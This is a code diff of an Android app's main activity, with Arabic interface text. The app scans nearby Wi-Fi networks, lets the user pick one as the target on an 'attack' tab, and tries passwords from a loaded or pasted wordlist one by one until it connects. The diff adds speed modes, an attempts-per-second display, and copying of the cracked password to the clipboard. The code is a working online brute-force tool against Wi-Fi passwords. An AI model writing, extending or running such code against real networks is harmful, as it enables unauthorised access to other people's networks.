-            scanStatus.setText("الواي فاي مطفي");
-            scanStatus.setTextColor(RED);
-            return;
-        }
-        scanStatus.setText("جاري البحث...");
-        scanStatus.setTextColor(TXT_SEC);
-        registerReceiver(new BroadcastReceiver() {
-            @Override
-            public void onReceive(Context ctx, Intent i) {
-                try { unregisterReceiver(this); } catch (Exception ignored) {}
-                showNetworks();
+    private void rebuildSpeedRow(LinearLayout speedRow) {
+        for (int i = 0; i < 3; i++) {
+            View btn = speedRow.findViewWithTag("speed_" + i);
+            if (btn instanceof TextView) {
+                TextView tb = (TextView) btn;
+                tb.setTextColor(i == speedMode ? 0xFF000000 : SPEED_COLORS[i]);
+                tb.setBackground(pill(i == speedMode ? SPEED_COLORS[i] : (SPEED_COLORS[i] & 0x20FFFFFF), dp(12)));
             }
-        }, new IntentFilter(WifiManager.SCAN_RESULTS_AVAILABLE_ACTION));
-        if (!wifiManager.startScan()) handler.postDelayed(this::showNetworks, 500);
-    }
-
-    private void showNetworks() {
-        List<ScanResult> results;
-        try { results = wifiManager.getScanResults(); } catch (SecurityException e) { return; }
-
-        java.util.Map<String, ScanResult> best = new java.util.LinkedHashMap<>();
-        for (ScanResult r : results) {
-            if (r.SSID == null || r.SSID.isEmpty()) continue;
-            ScanResult ex = best.get(r.SSID);
-            if (ex == null || r.level > ex.level) best.put(r.SSID, r);
         }
-        List<ScanResult> filtered = new ArrayList<>(best.values());
-        Collections.sort(filtered, (a, b) -> b.level - a.level);
-
-        scanStatus.setText(filtered.size() + " شبكة");
-        scanStatus.setTextColor(TXT_SEC);
-
-        networkListLayout.removeAllViews();
-        for (ScanResult r : filtered) {
-            LinearLayout card = hStack();
-            card.setBackground(roundRect(CARD, dp(12)));
-            card.setPadding(dp(16), dp(14), dp(16), dp(14));
-            card.setGravity(Gravity.CENTER_VERTICAL);
-            card.setClickable(true);
-
-            // signal strength indicator (bars)
-            int bars = WifiManager.calculateSignalLevel(r.level, 5);
-            TextView sig = label(signalBars(bars), 16, signalColor(bars), true);
-            sig.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
-            sig.setLetterSpacing(0.1f);
-            LinearLayout.LayoutParams sigLp = wrapWrap();
-            sigLp.rightMargin = dp(14);
-            card.addView(sig, sigLp);
-
-            // network info column
-            LinearLayout col = vStack();
-
-            TextView name = label(r.SSID, 16, TXT, true);
-            col.addView(name, matchWrap());
-
-            String security = getSecurityType(r);
-            String detail = security + "  ·  " + r.frequency + " MHz";
-            TextView sub = label(detail, 11, TXT_SEC, false);
-            LinearLayout.LayoutParams subLp = matchWrap();
-            subLp.topMargin = dp(2);
-            col.addView(sub, subLp);
-
-            card.addView(col, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-
-            // arrow
-            TextView arrow = label("›", 22, TXT_SEC, false);
-            card.addView(arrow, wrapWrap());
-
-            final ScanResult sr = r;
-            card.setOnClickListener(v -> {
-                selectedSSID = sr.SSID;
-                selectedBSSID = sr.BSSID;
-                targetLabel.setText(sr.SSID);
-                targetLabel.setTextColor(TXT);
-                switchTab(TAB_ATTACK);
-            });
-
-            LinearLayout.LayoutParams cLp = matchWrap();
-            cLp.bottomMargin = dp(8);
-            networkListLayout.addView(card, cLp);
-        }
-    }
-
-    private String signalBars(int level) {
-        // 0-4 bars using block chars
-        StringBuilder sb = new StringBuilder();
-        for (int i = 0; i < 4; i++) {
-            sb.append(i < level ? "█" : "░");
-        }
-        return sb.toString();
-    }
-
-    private int signalColor(int level) {
-        if (level >= 4) return GREEN;
-        if (level >= 3) return ACCENT;
-        if (level >= 2) return ORANGE;
-        return RED;
-    }
-
-    private String getSecurityType(ScanResult r) {
-        String caps = r.capabilities;
-        if (caps.contains("WPA3")) return "WPA3";
-        if (caps.contains("WPA2")) return "WPA2";
-        if (caps.contains("WPA")) return "WPA";
-        if (caps.contains("WEP")) return "WEP";
-        return "Open";
-    }
-
-    // ═══════════════════════════════════════════════════════════
-    //  FILE / PASTE
-    // ═══════════════════════════════════════════════════════════
-
-    private void pickFile() {
-        if (running) return;
-        Intent intent = new Intent(Intent.ACTION_OPEN_DOCUMENT);
-        intent.addCategory(Intent.CATEGORY_OPENABLE);
-        intent.setType("text/*");
-        try { startActivityForResult(intent, FILE_PICK); }
-        catch (Exception e) {
-            Intent fb = new Intent(Intent.ACTION_GET_CONTENT);
-            fb.setType("*/*");
-            startActivityForResult(fb, FILE_PICK);
-        }
-    }
-
-    @Override
-    protected void onActivityResult(int req, int res, Intent data) {
-        if (req == FILE_PICK && res == RESULT_OK && data != null && data.getData() != null) {
-            loadWordlistFromUri(data.getData());
-        }
-    }
-
-    private void pasteWordlist() {
-        ClipboardManager clip = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
-        if (clip == null || !clip.hasPrimaryClip()) {
-            wlLabel.setText("الحافظة فارغة");
-            wlLabel.setTextColor(RED);
-            return;
-        }
-        ClipData cd = clip.getPrimaryClip();
-        if (cd == null || cd.getItemCount() == 0) return;
-        CharSequence text = cd.getItemAt(0).getText();
-        if (text == null || text.length() == 0) {
-            wlLabel.setText("الحافظة فارغة");
-            wlLabel.setTextColor(RED);
-            return;
-        }
-
-        wordlist.clear();
-        String[] lines = text.toString().split("\\n");
-        for (String line : lines) {
-            line = line.trim();
-            if (!line.isEmpty()) wordlist.add(line);
-        }
-        if (wordlist.isEmpty()) return;
-
-        wlFileName = "clipboard";
-        wlLabel.setText(wordlist.size() + " كلمة (ملصوقة)");
-        wlLabel.setTextColor(CYAN);
-        buildPasswordList();
-    }
-
-    private void loadWordlistFromUri(Uri uri) {
-        wordlist.clear();
-        try {
-            String name = "wordlist.txt";
-            try (Cursor c = getContentResolver().query(uri, null, null, null, null)) {
-                if (c != null && c.moveToFirst()) {
-                    int idx = c.getColumnIndex(OpenableColumns.DISPLAY_NAME);
-                    if (idx >= 0) name = c.getString(idx);
-                }
-            }
-            if (name.contains(".")) name = name.substring(0, name.lastIndexOf('.'));
-            wlFileName = name;
-
-            InputStream is = getContentResolver().openInputStream(uri);
-            BufferedReader reader = new BufferedReader(new InputStreamReader(is));
-            String line;
-            while ((line = reader.readLine()) != null) {
-                line = line.trim();
-                if (!line.isEmpty()) wordlist.add(line);
-            }
-            reader.close();
-        } catch (Exception e) {
-            wordlist.clear();
-            return;
-        }
-
-        if (wordlist.isEmpty()) return;
-
-        wlLabel.setText(wordlist.size() + " كلمة  ·  " + wlFileName);
-        wlLabel.setTextColor(TXT_SEC);
-        buildPasswordList();
+        speedLabel.setText(SPEED_NAMES[speedMode]);
+        speedLabel.setTextColor(SPEED_COLORS[speedMode]);
     }
 
     private void buildPasswordList() {
         passwordListLayout.removeAllViews();
         statusLabels.clear();
-        passwordRows.clear();
 
         for (int i = 0; i < wordlist.size(); i++) {
             LinearLayout row = hStack();
-            row.setPadding(dp(12), dp(8), dp(12), dp(8));
+            row.setPadding(dp(10), dp(7), dp(10), dp(7));
             row.setGravity(Gravity.CENTER_VERTICAL);
-            if (i % 2 == 0) row.setBackgroundColor(0x08FFFFFF);
+            if (i % 2 == 0) row.setBackgroundColor(0x06FFFFFF);
 
-            // number
-            TextView num = label(String.valueOf(i + 1), 12, TXT_SEC, true);
+            TextView num = label(String.valueOf(i + 1), 11, TXT_DARK, true);
             num.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
             num.setGravity(Gravity.CENTER);
-            row.addView(num, lp(dp(30), ViewGroup.LayoutParams.WRAP_CONTENT));
+            row.addView(num, lp(dp(28), wrap()));
 
-            // password
-            TextView pass = label(wordlist.get(i), 14, TXT, false);
+            TextView pass = label(wordlist.get(i), 13, TXT, false);
             pass.setTypeface(Typeface.MONOSPACE);
             pass.setSingleLine(true);
             pass.setEllipsize(TextUtils.TruncateAt.END);
-            row.addView(pass, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+            row.addView(pass, new LinearLayout.LayoutParams(0, wrap(), 1f));
 
-            // status
-            TextView status = label("--", 11, TXT_SEC, true);
+            TextView status = label("·", 11, TXT_DARK, true);
             status.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
             status.setGravity(Gravity.END);
-            row.addView(status, lp(dp(72), ViewGroup.LayoutParams.WRAP_CONTENT));
+            row.addView(status, lp(dp(60), wrap()));
 
             statusLabels.add(status);
-            passwordRows.add(row);
             passwordListLayout.addView(row, matchWrap());
         }
 
         progressBar.setMax(wordlist.size());
         progressBar.setProgress(0);
-        progressText.setText("0 / " + wordlist.size());
+        progressText.setText("0/" + wordlist.size());
     }
 
     // ═══════════════════════════════════════════════════════════
@@ -737,28 +578,22 @@ public class MainActivity extends android.app.Activity {
     // ═══════════════════════════════════════════════════════════
 
     private void onStartStop() {
-        if (running) {
-            stopRequested = true;
-            startBtnLabel.setText("...");
-            return;
-        }
+        if (running) { stopRequested = true; startBtnLabel.setText("..."); return; }
 
         if (selectedSSID == null) {
-            targetLabel.setText("اختر شبكة أولا");
-            targetLabel.setTextColor(RED);
-            return;
+            Toast.makeText(this, "اختر شبكة أولا", Toast.LENGTH_SHORT).show();
+            switchTab(TAB_SCAN); return;
         }
         if (wordlist.isEmpty()) {
-            wlLabel.setText("حمّل ملف أو الصق كلمات مرور");
-            wlLabel.setTextColor(RED);
-            return;
+            loadEditorToWordlist();
+            if (!wordlist.isEmpty()) buildPasswordList();
+        }
+        if (wordlist.isEmpty()) {
+            Toast.makeText(this, "أدخل كلمات مرور أولا", Toast.LENGTH_SHORT).show();
+            switchTab(TAB_EDITOR); return;
         }
 
-        // reset
-        for (TextView tv : statusLabels) {
-            tv.setText("--");
-            tv.setTextColor(TXT_SEC);
-        }
+        for (TextView tv : statusLabels) { tv.setText("·"); tv.setTextColor(TXT_DARK); }
         resultBanner.setVisibility(View.GONE);
 
         running = true;
@@ -770,6 +605,17 @@ public class MainActivity extends android.app.Activity {
         startBtnLabel.setBackground(pill(RED, dp(20)));
         progressBar.setMax(wordlist.size());
         progressBar.setProgress(0);
+        ppsLabel.setText("");
+
+        handler.post(new Runnable() {
+            @Override public void run() {
+                if (!running) return;
+                float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
+                timerLabel.setText(String.format("%.1fs", elapsed));
+                if (currentIndex > 0 && elapsed > 0) ppsLabel.setText(String.format("%.1f/s", currentIndex / elapsed));
+                handler.postDelayed(this, 200);
+            }
+        });
 
         runNext();
     }
@@ -785,17 +631,14 @@ public class MainActivity extends android.app.Activity {
 
         handler.post(() -> {
             if (idx < statusLabels.size()) {
-                statusLabels.get(idx).setText("TESTING");
+                statusLabels.get(idx).setText(">>>>");
                 statusLabels.get(idx).setTextColor(ORANGE);
             }
             progressBar.setProgress(idx + 1);
-            progressText.setText((idx + 1) + " / " + wordlist.size());
-            float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
-            timerLabel.setText(String.format("%.1fs", elapsed));
-
+            progressText.setText((idx + 1) + "/" + wordlist.size());
             if (idx < passwordListLayout.getChildCount()) {
                 View child = passwordListLayout.getChildAt(idx);
-                passwordScroll.smoothScrollTo(0, child.getTop());
+                passwordScroll.smoothScrollTo(0, Math.max(0, child.getTop() - dp(60)));
             }
         });
 
@@ -807,11 +650,10 @@ public class MainActivity extends android.app.Activity {
                         statusLabels.get(idx).setTextColor(GREEN);
                     } else {
                         statusLabels.get(idx).setText("WRONG");
-                        statusLabels.get(idx).setTextColor(0xFF555558);
+                        statusLabels.get(idx).setTextColor(0xFF48484A);
                     }
                 }
             });
-
             if (success) {
                 handler.post(() -> finishCheck(true, pass));
             } else {
@@ -823,57 +665,93 @@ public class MainActivity extends android.app.Activity {
 
     private void finishCheck(boolean found, String password) {
         running = false;
-        startBtnLabel.setText("ابدأ");
-        startBtnLabel.setBackground(pill(ACCENT, dp(20)));
-
         float elapsed = (System.currentTimeMillis() - startTime) / 1000f;
         timerLabel.setText(String.format("%.1fs", elapsed));
+        startBtnLabel.setText("ابدأ");
+        startBtnLabel.setBackground(pill(GREEN, dp(20)));
 
         if (found && password != null) {
-            resultText.setText("كلمة المرور:  " + password);
+            foundPasswords.add(password);
+            resultText.setText("تم العثور على كلمة المرور:");
+            resultPass.setText(password);
+            resultPass.setVisibility(View.VISIBLE);
+            setCardBg(resultBanner, GREEN);
             resultText.setTextColor(0xFF000000);
-            resultBanner.setBackground(roundRect(GREEN, dp(10)));
+            resultPass.setTextColor(0xFF000000);
             resultBanner.setVisibility(View.VISIBLE);
+
+            try {
+                ClipboardManager cm = (ClipboardManager) getSystemService(CLIPBOARD_SERVICE);
+                if (cm != null) cm.setPrimaryClip(ClipData.newPlainText("pw", password));
+            } catch (Exception ignored) {}
+
+            try {
+                Vibrator vib = (Vibrator) getSystemService(VIBRATOR_SERVICE);
+                if (vib != null) {
+                    if (Build.VERSION.SDK_INT >= 26) vib.vibrate(VibrationEffect.createOneShot(300, VibrationEffect.DEFAULT_AMPLITUDE));
+                    else vib.vibrate(300);
+                }
+            } catch (Exception ignored) {}
+
+            Toast.makeText(this, "تم نسخ كلمة المرور", Toast.LENGTH_LONG).show();
+
         } else if (stopRequested) {
-            resultText.setText("تم الإيقاف");
+            resultText.setText("تم الإيقاف عند " + currentIndex + "/" + wordlist.size());
+            resultPass.setVisibility(View.GONE);
+            setCardBg(resultBanner, CARD_ALT);
             resultText.setTextColor(TXT);
-            resultBanner.setBackground(roundRect(0xFF333336, dp(10)));
             resultBanner.setVisibility(View.VISIBLE);
         } else {
             resultText.setText("لم يتم العثور على كلمة المرور");
+            resultPass.setVisibility(View.GONE);
+            setCardBg(resultBanner, CARD_ALT);
             resultText.setTextColor(TXT);
-            resultBanner.setBackground(roundRect(0xFF333336, dp(10)));
             resultBanner.setVisibility(View.VISIBLE);
         }
+        reconnectOriginal();
+    }
+
+    private void setCardBg(View banner, int color) {
+        if (banner instanceof ViewGroup && ((ViewGroup) banner).getChildCount() > 0)
+            ((ViewGroup) banner).getChildAt(0).setBackground(roundRect(color, dp(12)));
+    }
+
+    @SuppressWarnings("deprecation")
+    private void reconnectOriginal() {
+        if (originalSSID == null) return;
+        try {
+            List<WifiConfiguration> configs = wifiManager.getConfiguredNetworks();
+            if (configs != null) {
+                String quoted = "\"" + originalSSID + "\"";
+                for (WifiConfiguration c : configs) {
+                    if (quoted.equals(c.SSID)) { wifiManager.enableNetwork(c.networkId, true); wifiManager.reconnect(); break; }
+                }
+            }
+        } catch (Exception ignored) {}
     }
 
     // ═══════════════════════════════════════════════════════════
-    //  WIFI TEST ENGINE
+    //  WIFI ENGINE
     // ═══════════════════════════════════════════════════════════
 
     private interface PassCB { void onResult(boolean ok); }
     private interface LegacyCB { void onResult(Boolean ok); }
-    private boolean legacyBlocked = false;
 
     private void tryPassword(String ssid, String pass, PassCB cb) {
         if (!legacyBlocked) {
             tryLegacyQuiet(ssid, pass, result -> {
                 if (result != null) { cb.onResult(result); return; }
                 legacyBlocked = true;
-                if (Build.VERSION.SDK_INT >= 29) {
-                    trySpecifier(ssid, pass, cb);
-                } else cb.onResult(false);
+                if (Build.VERSION.SDK_INT >= 29) trySpecifier(ssid, pass, cb);
+                else cb.onResult(false);
             });
         } else if (Build.VERSION.SDK_INT >= 29) {
             trySpecifier(ssid, pass, cb);
-        } else {
-            cb.onResult(false);
-        }
+        } else cb.onResult(false);
     }
 
     @SuppressWarnings("deprecation")
     private void tryLegacyQuiet(String ssid, String pass, LegacyCB cb) {
-        // pre-cleanup
         try {
             List<WifiConfiguration> existing = wifiManager.getConfiguredNetworks();
             if (existing != null) {
@@ -899,38 +777,33 @@ public class MainActivity extends android.app.Activity {
         if (id == -1) { cb.onResult(null); return; }
 
         wifiManager.disconnect();
-        if (!wifiManager.enableNetwork(id, true)) {
-            wifiManager.removeNetwork(id);
-            cb.onResult(null); return;
-        }
+        if (!wifiManager.enableNetwork(id, true)) { wifiManager.removeNetwork(id); cb.onResult(null); return; }
         wifiManager.reconnect();
 
-        final int MAX_POLLS = 10;
-        final int POLL_MS = 400;
+        final int pollMs = POLL_MS_MODES[speedMode];
+        final int maxPolls = MAX_POLLS_MODES[speedMode];
         final int netId = id;
-        final String targetSSID = ssid;
 
         new Thread(() -> {
             boolean connected = false;
             boolean handshakeSeen = false;
 
-            for (int poll = 0; poll < MAX_POLLS; poll++) {
-                try { Thread.sleep(POLL_MS); } catch (InterruptedException e) { break; }
+            for (int poll = 0; poll < maxPolls; poll++) {
+                try { Thread.sleep(pollMs); } catch (InterruptedException e) { break; }
                 if (stopRequested) break;
 
                 try {
                     android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
                     if (wi != null) {
                         SupplicantState ss = wi.getSupplicantState();
-                        if (ss == SupplicantState.FOUR_WAY_HANDSHAKE
-                                || ss == SupplicantState.GROUP_HANDSHAKE
-                                || ss == SupplicantState.ASSOCIATING
-                                || ss == SupplicantState.ASSOCIATED) {
+                        if (ss == SupplicantState.FOUR_WAY_HANDSHAKE || ss == SupplicantState.GROUP_HANDSHAKE
+                                || ss == SupplicantState.ASSOCIATING || ss == SupplicantState.ASSOCIATED) {
                             handshakeSeen = true;
                         }
-                        if (handshakeSeen && (ss == SupplicantState.DISCONNECTED
-                                || ss == SupplicantState.INACTIVE)) {
-                            break;
+                        if (handshakeSeen && (ss == SupplicantState.DISCONNECTED || ss == SupplicantState.INACTIVE)) break;
+                        if (ss == SupplicantState.COMPLETED) {
+                            String cur = wi.getSSID() != null ? wi.getSSID().replace("\"", "") : "";
+                            if (cur.equals(ssid)) { connected = true; break; }
                         }
                     }
                 } catch (Exception ignored) {}
@@ -942,18 +815,7 @@ public class MainActivity extends android.app.Activity {
                         android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
                         if (wi != null && wi.getSSID() != null) {
                             String cur = wi.getSSID().replace("\"", "");
-                            if (cur.equals(targetSSID)) { connected = true; break; }
-                        }
-                    }
-                } catch (Exception ignored) {}
-
-                try {
-                    android.net.wifi.WifiInfo wi = wifiManager.getConnectionInfo();
-                    if (wi != null && wi.getSupplicantState() == SupplicantState.COMPLETED) {
-                        String cur = wi.getSSID() != null ? wi.getSSID().replace("\"", "") : "";
-                        if (cur.equals(targetSSID)) {
-                            try { Thread.sleep(300); } catch (InterruptedException ignored2) {}
-                            connected = true; break;
+                            if (cur.equals(ssid)) { connected = true; break; }
                         }
                     }
                 } catch (Exception ignored) {}
@@ -1003,77 +865,222 @@ public class MainActivity extends android.app.Activity {
                 try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception e) {}
                 activeCallback = null; cb.onResult(false);
             }
-        }, 5000);
+        }, 4000);
     }
 
     // ═══════════════════════════════════════════════════════════
-    //  UI HELPERS
+    //  SCAN
     // ═══════════════════════════════════════════════════════════
 
-    private TextView label(String text, int sp, int color, boolean bold) {
-        TextView tv = new TextView(this);
-        tv.setText(text);
-        tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, sp);
-        tv.setTextColor(color);
-        if (bold) tv.setTypeface(Typeface.DEFAULT_BOLD);
-        return tv;
+    private void startScan() {
+        if (!wifiManager.isWifiEnabled()) {
+            scanStatus.setText("الواي فاي مطفي");
+            scanStatus.setTextColor(RED);
+            return;
+        }
+        scanStatus.setText("جاري البحث...");
+        scanStatus.setTextColor(TXT_DIM);
+        registerReceiver(new BroadcastReceiver() {
+            @Override public void onReceive(Context ctx, Intent i) {
+                try { unregisterReceiver(this); } catch (Exception ignored) {}
+                showNetworks();
+            }
+        }, new IntentFilter(WifiManager.SCAN_RESULTS_AVAILABLE_ACTION));
+        if (!wifiManager.startScan()) handler.postDelayed(this::showNetworks, 500);
     }
 
-    private LinearLayout vStack() {
-        LinearLayout ll = new LinearLayout(this);
-        ll.setOrientation(LinearLayout.VERTICAL);
-        return ll;
-    }
+    private void showNetworks() {
+        List<ScanResult> results;
+        try { results = wifiManager.getScanResults(); } catch (SecurityException e) { return; }
 
-    private LinearLayout hStack() {
-        LinearLayout ll = new LinearLayout(this);
-        ll.setOrientation(LinearLayout.HORIZONTAL);
-        return ll;
-    }
+        java.util.Map<String, ScanResult> best = new java.util.LinkedHashMap<>();
+        for (ScanResult r : results) {
+            if (r.SSID == null || r.SSID.isEmpty()) continue;
+            ScanResult ex = best.get(r.SSID);
+            if (ex == null || r.level > ex.level) best.put(r.SSID, r);
+        }
+        List<ScanResult> filtered = new ArrayList<>(best.values());
+        Collections.sort(filtered, (a, b) -> b.level - a.level);
 
-    private GradientDrawable roundRect(int color, int radius) {
-        GradientDrawable d = new GradientDrawable();
-        d.setShape(GradientDrawable.RECTANGLE);
-        d.setColor(color);
-        d.setCornerRadius(radius);
-        return d;
-    }
+        scanStatus.setText(filtered.size() + " شبكة");
+        scanStatus.setTextColor(TXT_DIM);
+        networkListLayout.removeAllViews();
 
-    private GradientDrawable pill(int color, int radius) {
-        return roundRect(color, radius);
-    }
+        for (ScanResult r : filtered) {
+            LinearLayout card = hStack();
+            card.setBackground(roundRect(CARD, dp(12)));
+            card.setPadding(dp(14), dp(13), dp(14), dp(13));
+            card.setGravity(Gravity.CENTER_VERTICAL);
+            card.setClickable(true);
 
-    private int dp(int v) {
-        return (int) TypedValue.applyDimension(TypedValue.COMPLEX_UNIT_DIP, v, getResources().getDisplayMetrics());
-    }
+            int bars = WifiManager.calculateSignalLevel(r.level, 5);
+            TextView sig = label(sigBars(bars), 14, sigColor(bars), true);
+            sig.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+            LinearLayout.LayoutParams sigLp = wrapWrap(); sigLp.rightMargin = dp(12);
+            card.addView(sig, sigLp);
 
-    private LinearLayout.LayoutParams matchWrap() {
-        return new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-    }
+            LinearLayout col = vStack();
+            col.addView(label(r.SSID, 15, TXT, true), matchWrap());
 
-    private LinearLayout.LayoutParams wrapWrap() {
-        return new LinearLayout.LayoutParams(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-    }
+            String sec = getSec(r);
+            boolean isSel = r.SSID.equals(selectedSSID);
+            String sub = sec + " · " + r.frequency + "MHz";
+            if (isSel) sub += " · ◉";
+            TextView detail = label(sub, 11, isSel ? GREEN : TXT_DIM, false);
+            LinearLayout.LayoutParams dLp = matchWrap(); dLp.topMargin = dp(1);
+            col.addView(detail, dLp);
+            card.addView(col, new LinearLayout.LayoutParams(0, wrap(), 1f));
 
-    private LinearLayout.LayoutParams lp(int w, int h) {
-        return new LinearLayout.LayoutParams(w, h);
-    }
+            if (isSel) card.addView(label("◉", 18, GREEN, true), wrapWrap());
 
-    private FrameLayout.LayoutParams frameFill() {
-        return new FrameLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT);
-    }
+            final ScanResult sr = r;
+            card.setOnClickListener(v -> {
+                selectedSSID = sr.SSID;
+                selectedBSSID = sr.BSSID;
+                targetLabel.setText(sr.SSID);
+                targetLabel.setTextColor(TXT);
+                showNetworks();
+                Toast.makeText(this, sr.SSID, Toast.LENGTH_SHORT).show();
+            });
 
-    @Override
-    protected void onResume() {
-        super.onResume();
-    }
-
-    @Override
-    protected void onDestroy() {
-        super.onDestroy();
-        stopRequested = true;
-        if (activeCallback != null) {
-            try { connManager.unregisterNetworkCallback(activeCallback); } catch (Exception e) {}
+            LinearLayout.LayoutParams cLp = matchWrap(); cLp.bottomMargin = dp(6);
+            networkListLayout.addView(card, cLp);
         }
     }
+
+    private String sigBars(int l) { StringBuilder s = new StringBuilder(); for (int i = 0; i < 4; i++) s.append(i < l ? "█" : "░"); return s.toString(); }
+    private int sigColor(int l) { return l >= 4 ? GREEN : l >= 3 ? ACCENT : l >= 2 ? ORANGE : RED; }
+    private String getSec(ScanResult r) { String c = r.capabilities; return c.contains("WPA3") ? "WPA3" : c.contains("WPA2") ? "WPA2" : c.contains("WPA") ? "WPA" : c.contains("WEP") ? "WEP" : "Open"; }
+
+    // ═══════════════════════════════════════════════════════════
+    //  FILE PICKER
+    // ═══════════════════════════════════════════════════════════
+
+    private void pickFile() {
+        Intent intent = new Intent(Intent.ACTION_OPEN_DOCUMENT);
+        intent.addCategory(Intent.CATEGORY_OPENABLE);
+        intent.setType("text/*");
+        try { startActivityForResult(intent, FILE_PICK); }
+        catch (Exception e) {
+            Intent fb = new Intent(Intent.ACTION_GET_CONTENT); fb.setType("*/*");
+            startActivityForResult(fb, FILE_PICK);
+        }
+    }
+
+    @Override
+    protected void onActivityResult(int req, int res, Intent data) {
+        if (req == FILE_PICK && res == RESULT_OK && data != null && data.getData() != null)
+            loadFileToEditor(data.getData());
+    }
+
+    private void loadFileToEditor(Uri uri) {
+        try {
+            InputStream is = getContentResolver().openInputStream(uri);
+            BufferedReader reader = new BufferedReader(new InputStreamReader(is));
+            StringBuilder sb = new StringBuilder();
+            String line;
+            while ((line = reader.readLine()) != null) { line = line.trim(); if (!line.isEmpty()) { if (sb.length() > 0) sb.append("\n"); sb.append(line); } }
+            reader.close();
+            String current = editorField.getText().toString();
+            if (!current.trim().isEmpty() && !current.endsWith("\n")) current += "\n";
+            editorField.setText(current + sb.toString());
+            editorField.setSelection(editorField.getText().length());
+            updateLineCount();
+            String name = "file";
+            try (Cursor c = getContentResolver().query(uri, null, null, null, null)) {
+                if (c != null && c.moveToFirst()) { int idx = c.getColumnIndex(OpenableColumns.DISPLAY_NAME); if (idx >= 0) name = c.getString(idx); }
+            }
+            Toast.makeText(this, "تم: " + name, Toast.LENGTH_SHORT).show();
+        } catch (Exception e) { Toast.makeText(this, "خطأ في الملف", Toast.LENGTH_SHORT).show(); }
+    }
+
+    // ═══════════════════════════════════════════════════════════
+    //  BOTTOM NAV
+    // ═══════════════════════════════════════════════════════════
+
+    private LinearLayout buildBottomNav() {
+        LinearLayout wrapper = vStack();
+        wrapper.addView(divider(), matchWrap());
+        LinearLayout nav = hStack();
+        nav.setBackgroundColor(SURFACE);
+        nav.setGravity(Gravity.CENTER);
+        nav.setPadding(0, dp(6), 0, dp(8));
+
+        LinearLayout s = navItem("الشبكات");
+        LinearLayout e = navItem("المحرر");
+        LinearLayout a = navItem("الفحص");
+
+        navScanLabel = (TextView) s.getChildAt(1);
+        navEditorLabel = (TextView) e.getChildAt(1);
+        navAttackLabel = (TextView) a.getChildAt(1);
+        navScanDot = s.getChildAt(0);
+        navEditorDot = e.getChildAt(0);
+        navAttackDot = a.getChildAt(0);
+
+        s.setOnClickListener(v -> switchTab(TAB_SCAN));
+        e.setOnClickListener(v -> { if (!running) switchTab(TAB_EDITOR); });
+        a.setOnClickListener(v -> switchTab(TAB_ATTACK));
+
+        nav.addView(s, new LinearLayout.LayoutParams(0, wrap(), 1f));
+        nav.addView(e, new LinearLayout.LayoutParams(0, wrap(), 1f));
+        nav.addView(a, new LinearLayout.LayoutParams(0, wrap(), 1f));
+
+        wrapper.addView(nav, matchWrap());
+        updateNav();
+        return wrapper;
+    }
+
+    private LinearLayout navItem(String text) {
+        LinearLayout col = vStack();
+        col.setGravity(Gravity.CENTER_HORIZONTAL);
+        col.setPadding(0, dp(6), 0, dp(2));
+        col.setClickable(true);
+        View dot = new View(this);
+        dot.setBackground(pill(ACCENT, dp(3)));
+        col.addView(dot, lp(dp(5), dp(5)));
+        TextView lbl = label(text, 11, TXT_DIM, true);
+        lbl.setGravity(Gravity.CENTER);
+        LinearLayout.LayoutParams lp = wrapWrap(); lp.topMargin = dp(3);
+        col.addView(lbl, lp);
+        return col;
+    }
+
+    private void switchTab(int tab) {
+        if (running && tab != TAB_ATTACK) return;
+        currentTab = tab;
+        scanPage.setVisibility(tab == TAB_SCAN ? View.VISIBLE : View.GONE);
+        editorPage.setVisibility(tab == TAB_EDITOR ? View.VISIBLE : View.GONE);
+        attackPage.setVisibility(tab == TAB_ATTACK ? View.VISIBLE : View.GONE);
+        updateNav();
+    }
+
+    private void updateNav() {
+        navScanLabel.setTextColor(currentTab == TAB_SCAN ? TXT : TXT_DIM);
+        navEditorLabel.setTextColor(currentTab == TAB_EDITOR ? TXT : TXT_DIM);
+        navAttackLabel.setTextColor(currentTab == TAB_ATTACK ? TXT : TXT_DIM);
+        navScanDot.setVisibility(currentTab == TAB_SCAN ? View.VISIBLE : View.INVISIBLE);
+        navEditorDot.setVisibility(currentTab == TAB_EDITOR ? View.VISIBLE : View.INVISIBLE);
+        navAttackDot.setVisibility(currentTab == TAB_ATTACK ? View.VISIBLE : View.INVISIBLE);
+    }
+
+    // ═══════════════════════════════════════════════════════════
+    //  HELPERS
+    // ═══════════════════════════════════════════════════════════
+
+    private TextView label(String t, int sp, int c, boolean b) { TextView v = new TextView(this); v.setText(t); v.setTextSize(TypedValue.COMPLEX_UNIT_SP, sp); v.setTextColor(c); if (b) v.setTypeface(Typeface.DEFAULT_BOLD); return v; }
+    private TextView chipBtn(String t, int tc, int bg) { TextView b = label(t, 12, tc, true); b.setPadding(dp(14), dp(6), dp(14), dp(6)); b.setBackground(pill(bg, dp(12))); b.setGravity(Gravity.CENTER); return b; }
+    private LinearLayout vStack() { LinearLayout l = new LinearLayout(this); l.setOrientation(LinearLayout.VERTICAL); return l; }
+    private LinearLayout hStack() { LinearLayout l = new LinearLayout(this); l.setOrientation(LinearLayout.HORIZONTAL); return l; }
+    private View divider() { View v = new View(this); v.setBackgroundColor(DIVIDER); v.setMinimumHeight(dp(1)); return v; }
+    private GradientDrawable roundRect(int c, int r) { GradientDrawable d = new GradientDrawable(); d.setShape(GradientDrawable.RECTANGLE); d.setColor(c); d.setCornerRadius(r); return d; }
+    private GradientDrawable pill(int c, int r) { return roundRect(c, r); }
